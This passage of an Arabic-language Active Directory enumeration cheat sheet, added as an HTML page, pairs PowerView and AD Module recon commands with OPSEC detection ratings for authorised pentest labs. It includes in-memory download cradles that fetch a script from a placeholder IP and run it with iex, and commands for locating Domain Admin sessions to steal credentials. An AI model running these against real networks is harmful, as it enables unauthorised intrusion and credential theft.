@@ -1,0 +1,1337 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Enumeration | نوتات AD</title>
+<meta name="description" content="تعرف كل حاجة عن الدومين: اليوزرز والأجهزة والـ ACLs والـ GPOs والـ trusts، بـ PowerView و AD Module جنب بعض.">
+<link rel="alternate" hreflang="en" href="en/AD-Enumeration-Cheatsheet.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Enumeration | نوتات AD">
+<meta property="og:description" content="تعرف كل حاجة عن الدومين: اليوزرز والأجهزة والـ ACLs والـ GPOs والـ trusts، بـ PowerView و AD Module جنب بعض.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/AD-Enumeration-Cheatsheet.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="" data-ui="{&quot;lang&quot;:&quot;ar&quot;,&quot;copied&quot;:&quot;اتنسخ&quot;,&quot;copyFail&quot;:&quot;انسخ يدوي&quot;,&quot;none&quot;:&quot;مفيش نتايج لـ «{q}». جرّب كلمة أقصر أو الاسم الإنجليزي.&quot;,&quot;other&quot;:&quot;دوّر في النسخة الإنجليزي&quot;,&quot;count&quot;:&quot;{n} نتيجة&quot;,&quot;first&quot;:&quot;أول {m} من {n} نتيجة&quot;,&quot;fail&quot;:&quot;ملف البحث متحمّلش. اتأكد إن فولدر assets جنب الصفحة.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">روح للمحتوى</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>المحتويات</span></button>
+<a class="brand" href="index.html">نوتات AD</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>ابحث في النوتات</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="غيّر الوضع الفاتح أو الغامق" title="غيّر الوضع الفاتح أو الغامق"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="en/AD-Enumeration-Cheatsheet.html" lang="en" hreflang="en">English</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="النوتات والأقسام"><ol class="path"><li class="band b1"><span class="held">معاك يوزر عادي</span><ol><li class="cur"><a class="stop" href="AD-Enumeration-Cheatsheet.html" aria-current="page" dir="ltr">Enumeration</a><ol class="toc"><li><a href="#AD-Enumeration-Cheatsheet-s2">مفتاح تقييم الـ OPSEC</a></li><li><a href="#AD-Enumeration-Cheatsheet-s3">1. تحميل الأدوات (Loading)</a><ol><li><a href="#AD-Enumeration-Cheatsheet-s4">PowerView</a></li><li><a href="#AD-Enumeration-Cheatsheet-s5">AD Module</a></li><li><a href="#AD-Enumeration-Cheatsheet-s6">التحميل في الذاكرة (Download Cradles)</a></li></ol></li><li><a href="#AD-Enumeration-Cheatsheet-s7">2. PowerView ⇄ AD Module</a><ol><li><a href="#AD-Enumeration-Cheatsheet-s8">Domain Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s13">Users Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s21">Computer Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s24">Groups &amp; Members Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s29">Shares Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s31">OU &amp; GPO Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s42">ACLs Enumeration</a></li><li><a href="#AD-Enumeration-Cheatsheet-s54">Hunting (Local Admin &amp; Sessions)</a></li><li><a href="#AD-Enumeration-Cheatsheet-s55">Forest &amp; Trust Enumeration</a></li></ol></li><li><a href="#AD-Enumeration-Cheatsheet-s62">3. أدوات تانية</a><ol><li><a href="#AD-Enumeration-Cheatsheet-s63">Invoke-SessionHunter</a></li><li><a href="#AD-Enumeration-Cheatsheet-s64">Find-PSRemotingLocalAdminAccess / Find-WMILocalAdminAccess</a></li><li><a href="#AD-Enumeration-Cheatsheet-s65">SharpView</a></li><li><a href="#AD-Enumeration-Cheatsheet-s66">SharpHound + BloodHound</a></li><li><a href="#AD-Enumeration-Cheatsheet-s67">SharpADWS</a></li><li><a href="#AD-Enumeration-Cheatsheet-s68">ADSearch</a></li><li><a href="#AD-Enumeration-Cheatsheet-s69">StandIn</a></li></ol></li><li><a href="#AD-Enumeration-Cheatsheet-s70">4. أهدى طريقة (Most OPSEC Playbook)</a><ol><li><a href="#AD-Enumeration-Cheatsheet-s71">أنهي أداة أهدى؟</a></li><li><a href="#AD-Enumeration-Cheatsheet-s72">قواعد OPSEC عامة (طبّقها على أي أمر)</a></li><li><a href="#AD-Enumeration-Cheatsheet-s73">AD Module – كل المعلومات بأهدى شكل</a></li><li><a href="#AD-Enumeration-Cheatsheet-s83">SOAPHound – داتا BloodHound عن طريق ADWS</a></li><li><a href="#AD-Enumeration-Cheatsheet-s84">[adsisearcher] – من غير أي أداة</a></li></ol></li><li><a href="#AD-Enumeration-Cheatsheet-s88">5. خريطة إنومريشن كل هجوم (Attack-Specific Enumeration)</a><ol><li><a href="#AD-Enumeration-Cheatsheet-s89">الجدول الشامل</a></li></ol></li><li><a href="#AD-Enumeration-Cheatsheet-s108">سكريبت Recon سريع (All-in-one)</a></li></ol></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">إنت أدمن على جهاز</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">إنت Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">في أي مرحلة</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Enumeration-Cheatsheet-s1">Active Directory Enumeration – Cheat Sheet</h1>
+<p class="need b1"><span>محتاج تبدأ وإنت:</span> معاك يوزر عادي</p>
+
+<blockquote>
+<p class="k k-intro">مرجع لأوامر الـ Enumeration في Active Directory‏.‏ مقسّم حسب الأداة‏:‏ <strong>PowerView ⇄ AD Module</strong> جنب بعض‏،‏ وبعدهم <strong>أدوات تانية</strong>‏.‏ كل أمر معاه شرح بالعربي وتقييم <strong>OPSEC</strong>‏.‏</p>
+<p class="k k-warn">للاستخدام في اللابات والاختبارات المصرّح بيها فقط‏.‏</p>
+</blockquote>
+<h3 id="AD-Enumeration-Cheatsheet-s2">مفتاح تقييم الـ OPSEC <a class="anchor" href="#AD-Enumeration-Cheatsheet-s2" aria-label="لينك القسم ده">#</a></h3>
+<ul>
+<li><span class="sig low" role="img" aria-label="هادي"></span> <strong>منخفض</strong> – استعلام LDAP / ADWS عادي‏،‏ شبه ترافيك الإدارة الطبيعي‏.‏</li>
+<li><span class="sig med" role="img" aria-label="متوسط"></span> <strong>متوسط</strong> – استعلام واسع أو على objects حساسة (Domain Admins, ACLs, SPNs)‏؛‏ ممكن يتسجل في MDI أو SIEM‏.‏</li>
+<li><span class="sig high" role="img" aria-label="صاخب"></span> <strong>عالي</strong> – بيلف على أجهزة كتير (SMB / RPC / WMI) أو بيعمل تعديل‏؛‏ غالبًا بيتكشف (MDI‏،‏ EDR‏،‏ Event Logs)‏.‏</li>
+</ul>
+<blockquote>
+<p class="k k-tip"><strong>فرق عام في الـ OPSEC بين الأداتين‏:‏</strong></p>
+<ul>
+<li><strong>PowerView</strong> سكريبت PowerShell مشهور جدًا ‏←‏ الـ AMSI و Defender بيعرفوه بالـ signature‏،‏ وكل أوامره بتتسجل في <strong>Script Block Logging (Event 4104)</strong>‏.‏ بيكلم الـ DC بـ <strong>LDAP (389)</strong>‏.‏</li>
+<li><strong>AD Module</strong> DLL موقّعة من مايكروسوفت (<code>Microsoft.ActiveDirectory.Management.dll</code>) ‏←‏ مش بيتمسك كـ malware‏،‏ وترافيكه بيروح لـ <strong>ADWS (9389)</strong> زي أدوات الإدارة الطبيعية‏.‏ عيبه إنه مفيهوش أوامر hunting (sessions / local admin / shares)‏.‏</li>
+</ul>
+</blockquote>
+<h2 id="AD-Enumeration-Cheatsheet-s3"><span class="num">1‏.‏</span> تحميل الأدوات (Loading) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s3" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="AD-Enumeration-Cheatsheet-s4">PowerView <a class="anchor" href="#AD-Enumeration-Cheatsheet-s4" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit/blob/dev/Recon/PowerView.ps1"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>. C:\AD\Tools\PowerView.ps1</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ dot sourcing (النقطة في الأول) بيشغّل السكريبت جوه الـ session الحالية‏،‏ فكل الـ functions بتفضل متاحة‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> ملف على الديسك + signature معروف ‏←‏ Defender بيمسكه غالبًا‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s5">AD Module <a class="anchor" href="#AD-Enumeration-Cheatsheet-s5" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/samratashok/ADModule"><svg aria-hidden="true"><use href="#i-git"/></svg>samratashok/ADModule</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Import-Module C:\AD\Tools\ADModule-master\Microsoft.ActiveDirectory.Management.dll
+Import-Module C:\AD\Tools\ADModule-master\ActiveDirectory\ActiveDirectory.psd1</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيستورد الـ Active Directory Module الرسمي من غير ما RSAT يكون متسطب على الجهاز‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> DLL موقّعة من مايكروسوفت‏،‏ مش بتتمسك كـ malware‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-Command -Module &lt;modulename&gt;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيعرض كل أوامر موديول معيّن‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s6">التحميل في الذاكرة (Download Cradles) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s6" aria-label="لينك القسم ده">#</a></h3>
+<blockquote>
+<p class="k k-tip">كل الطرق دي بتنزّل السكريبت من سيرفر HTTP وتنفّذه في الذاكرة من غير ما يتكتب على الديسك‏.‏ غيّر <code>&lt;IP&gt;</code> و <code>&lt;PORT&gt;</code>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC للكل‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> مش بتسيب ملف على الديسك‏،‏ بس <strong>AMSI بيفحص المحتوى قبل التنفيذ</strong> و Script Block Logging بيسجّله‏،‏ فـ PowerView هيتمسك برضه لو الحماية شغالة‏.‏</p>
+</blockquote>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>iex (New-Object Net.WebClient).DownloadString('http://&lt;IP&gt;/PowerView.ps1')</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>Net.WebClient</code> بينزّل السكريبت كـ string و <code>iex</code> بينفّذه‏.‏ الأشهر وبالتالي الأكتر مراقبة‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>$ie=New-Object -ComObject InternetExplorer.Application;$ie.visible=$False;$ie.navigate('http://&lt;IP&gt;:&lt;PORT&gt;/powerview.ps1');sleep 5;$response=$ie.Document.body.innerHTML;$ie.quit();iex $response</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيفتح Internet Explorer مخفي‏،‏ يروح للرابط‏،‏ يستنى 5 ثواني وياخد المحتوى وينفّذه‏.‏ الطلب بيطلع من <code>iexplore.exe</code> مش <code>powershell.exe</code> فممكن يعدّي من proxy بيسمح للمتصفح بس‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>$h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://&lt;IP&gt;:&lt;PORT&gt;/script.ps1',$false);$h.send();iex $h.responseText</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> COM object بتاع XMLHTTP بيعمل GET (الـ <code>$false</code> = synchronous) وبيتنفّذ <code>responseText</code>‏.‏ بيستخدم إعدادات الـ proxy بتاعة النظام‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>$wr = [System.NET.WebRequest]::Create(&quot;http://&lt;IP&gt;:&lt;PORT&gt;/script.ps1&quot;);$r = $wr.GetResponse();IEX ([System.IO.StreamReader]($r.GetResponseStream())).ReadToEnd()</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> request بكلاس <code>WebRequest</code>‏،‏ وبيقرا الـ response stream كله بـ <code>StreamReader</code> وينفّذه‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>iex (iwr &quot;http://&lt;IP&gt;/PowerView.ps1&quot; -UseBasicParsing).Content</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>iwr</code> = <code>Invoke-WebRequest</code> (PowerShell v3+)‏.‏ ⚠️ مينفعش تعمل <code>iex</code> على ملف <code>.psd1</code> (ده manifest مش كود) — استخدمه مع <code>.ps1</code> بس‏.‏</p>
+<h2 id="AD-Enumeration-Cheatsheet-s7"><span class="num">2‏.‏</span> PowerView ⇄ AD Module <a class="anchor" href="#AD-Enumeration-Cheatsheet-s7" aria-label="لينك القسم ده">#</a></h2>
+<blockquote>
+<p class="k k-tip">في كل أمر‏:‏ الأول <strong>PowerView</strong> وبعده <strong>AD Module</strong> المقابل‏.‏ لو مفيش مقابل مكتوب ❌‏.‏
+أسماء PowerView القديمة (<code>Get-Net*</code>) والجديدة (<code>Get-Domain*</code>) الاتنين شغالين في نسخة الـ dev‏.‏</p>
+</blockquote>
+<h3 id="AD-Enumeration-Cheatsheet-s8">Domain Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s8" aria-label="لينك القسم ده">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s9">معلومات الدومين <a class="anchor" href="#AD-Enumeration-Cheatsheet-s9" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetDomain                     <span class="c"> # <bdi dir="rtl">أو Get-Domain</bdi></span>
+Get-NetDomain -Domain &lt;domain&gt;    <span class="c"> # <bdi dir="rtl">دومين تاني</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADDomain
+Get-ADDomain -Identity &lt;domain&gt;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> اسم الدومين‏،‏ الـ Forest‏،‏ الـ DCs‏،‏ الـ PDC‏،‏ والـ Parent/Child domains‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s10">Domain SID <a class="anchor" href="#AD-Enumeration-Cheatsheet-s10" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainSID
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-ADDomain).DomainSID</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ SID بتاع الدومين — مهم في Golden Ticket و SID History‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s11">Domain Policy <a class="anchor" href="#AD-Enumeration-Cheatsheet-s11" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainPolicy
+(Get-DomainPolicy).&quot;SystemAccess&quot;     <span class="c"> # <bdi dir="ltr">Password policy</bdi></span>
+(Get-DomainPolicy).&quot;KerberosPolicy&quot;   <span class="c"> # <bdi dir="ltr">Kerberos policy</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADDefaultDomainPasswordPolicy
+Get-ADFineGrainedPasswordPolicy -Filter *</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> سياسة الباسوردات (الطول‏،‏ الـ lockout) وسياسة Kerberos (عمر التذاكر)‏.‏ لازم تعرفها قبل أي Password Spraying‏.‏ AD Module مفيهوش Kerberos policy بس بيجيب الـ Fine-Grained policies‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> (PowerView بيقرا ملف <code>GptTmpl.inf</code> من SYSVOL)</p>
+<h4 id="AD-Enumeration-Cheatsheet-s12">Domain Controllers <a class="anchor" href="#AD-Enumeration-Cheatsheet-s12" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainController
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADDomainController -Filter *</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> أسماء الـ DCs‏،‏ الـ IPs‏،‏ ونظام التشغيل‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h3 id="AD-Enumeration-Cheatsheet-s13">Users Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s13" aria-label="لينك القسم ده">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s14">كل اليوزرز <a class="anchor" href="#AD-Enumeration-Cheatsheet-s14" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser
+Get-DomainUser | select samaccountname,description,pwdlastset,logoncount
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter * -Properties *
+Get-ADUser -Filter * -Properties * | select samaccountname,description,pwdlastset,logoncount</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل يوزرز الدومين‏.‏ <code>logoncount</code> قليل أو <code>pwdlastset</code> قديم جدًا ممكن يعني <strong>Decoy / Honeytoken account</strong> — ابعد عنه‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> سحب كل اليوزرز بكل الخصائص استعلام كبير‏،‏ و MDI عنده detection لـ &quot;Account enumeration reconnaissance (LDAP)&quot;‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s15">اليوزرز المميزين (AdminCount) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s15" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetUser -AdminCount
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter 'adminCount -eq 1' -Properties adminCount</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> اليوزرز اللي <code>adminCount=1</code> — يعني (حاليًا أو قبل كده) أعضاء في جروبات مميزة‏.‏ أهداف عالية القيمة‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s16">جروبات اليوزر الحالي <a class="anchor" href="#AD-Enumeration-Cheatsheet-s16" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -Identity &quot;$env:username&quot; | select memberof
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADPrincipalGroupMembership -Identity $env:username | select name</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الجروبات اللي اليوزر الحالي عضو فيها مباشرةً‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s17">البحث في الـ Description <a class="anchor" href="#AD-Enumeration-Cheatsheet-s17" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainUser -LDAPFilter &quot;Description=*built*&quot; | Select name,Description
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -Filter 'Description -like &quot;*built*&quot;' -Properties Description | select name,Description</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الأدمنز ساعات بيكتبوا باسوردات في الـ Description‏.‏ جرّب <code>*pass*</code> و <code>*pwd*</code>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s18">SID History <a class="anchor" href="#AD-Enumeration-Cheatsheet-s18" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetUser -LDAPFilter '(sidHistory=*)'
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADUser -LDAPFilter '(sidHistory=*)' -Properties sidHistory</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> يوزرز عندهم <code>sidHistory</code> — ممكن يكون عندهم صلاحيات مخفية من دومين تاني‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s19">اليوزرز اللي عاملين Logon على جهاز <a class="anchor" href="#AD-Enumeration-Cheatsheet-s19" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetLoggedon -ComputerName &lt;servername&gt;
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+<bdi dir="rtl">❌ مفيش مقابل (ده استعلام RPC على الجهاز نفسه مش LDAP)</bdi></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> مين عامل logon دلوقتي على جهاز معيّن‏.‏ <strong>محتاج Local Admin على الجهاز الهدف‏.‏</strong></p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> بيستخدم <code>NetWkstaUserEnum</code> (RPC) على الجهاز مباشرةً‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s20">اليوزرز بالـ WMIC (أصلي في Windows) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s20" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>WMIC.exe useraccount get name,sid</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> أمر Windows built-in بيعرض الحسابات والـ SIDs‏.‏ ⚠️ WMIC اتلغى في الإصدارات الحديثة من Windows 11‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> / <span class="sig med" role="img" aria-label="متوسط"></span> (EDRs بتراقب <code>wmic.exe</code> كـ LOLBin)</p>
+<h3 id="AD-Enumeration-Cheatsheet-s21">Computer Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s21" aria-label="لينك القسم ده">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s22">كل الأجهزة <a class="anchor" href="#AD-Enumeration-Cheatsheet-s22" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainComputer | select dnshostname,operatingsystem
+Get-DomainComputer -Ping           <span class="c"> # <bdi dir="rtl">الأجهزة الشغالة بس</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADComputer -Filter * -Properties DNSHostName,OperatingSystem | select DNSHostName,OperatingSystem</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل الأجهزة في الدومين‏.‏ <code>-Ping</code> بيبعت ping لكل جهاز‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> للاستعلام العادي — <span class="sig high" role="img" aria-label="صاخب"></span> مع <code>-Ping</code> (ترافيك على كل الأجهزة)‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s23">أماكن الـ Domain Admins (Sessions) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s23" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Find-DomainUserLocation                <span class="c"> # <bdi dir="rtl">أجهزة فيها session لـ Domain Admin</bdi></span>
+Find-DomainUserLocation -CheckAccess   <span class="c"> # <bdi dir="rtl">+ هل إنت Local Admin عليها</bdi></span>
+Find-DomainUserLocation -Stealth       <span class="c"> # <bdi dir="rtl">File Servers و DFS بس</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+<bdi dir="rtl">❌ مفيش مقابل</bdi></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong></p>
+<ul>
+<li>الأول‏:‏ بيدوّر على الأجهزة اللي فيها Domain Admin عامل login (تقدر تحدد يوزر بـ <code>-UserIdentity</code> أو جروب بـ <code>-UserGroupIdentity</code>)‏.‏</li>
+<li><code>-CheckAccess</code>‏:‏ كمان بيشيّك إنت Local Admin عليها ولا لأ ‏←‏ لو أيوه‏،‏ تدخل تسحب credentials الأدمن‏.‏</li>
+<li><code>-Stealth</code>‏:‏ بيركّز على الـ File Servers بس (أهدى)‏.‏</li>
